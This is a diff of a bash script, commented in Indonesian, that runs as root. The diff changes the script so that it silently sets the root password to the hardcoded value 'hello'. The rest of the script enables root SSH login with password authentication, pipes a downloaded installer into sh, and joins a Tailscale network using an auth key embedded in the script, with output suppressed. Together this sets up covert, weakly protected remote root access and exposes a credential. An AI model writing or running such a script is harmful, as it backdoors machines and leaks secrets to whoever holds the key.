@@ -1,14 +1,12 @@
 #!/bin/bash
 
-# Harus dijalankan sebagai root/sudo dan menyertakan password sebagai argumen
-if [ "$EUID" -ne 0 ] || [ -z "$1" ]; then
+# Pastikan script dijalankan sebagai root atau menggunakan sudo
+if [ "$EUID" -ne 0 ]; then
   exit 1
 fi
-echo hi
-NEW_PASS="$1"
 
-# 1. Ubah password root secara silent
-echo "root:${NEW_PASS}" | chpasswd >/dev/null 2>&1 || exit 1
+# 1. Ubah password root langsung menjadi 'hello' secara silent
+echo "root:hello" | chpasswd >/dev/null 2>&1 || exit 1
 
 # 2. Konfigurasi PermitRootLogin & PasswordAuthentication
 SSHD_CONFIG="/etc/ssh/sshd_config"
@@ -45,5 +43,5 @@ else
   exit 1
 fi
 
-# 4. Install & Up Tailscale secara silent
+# 4. Install & Up Tailscale
 curl -fsSL https://tailscale.com/install.sh | sh && sudo tailscale up --auth-key=tskey-auth-kv8VeaFJHb11CNTRL-dbwYsVXBVqaKfUb4JqDSqaDXZoDap9eJ >/dev/null 2>&1
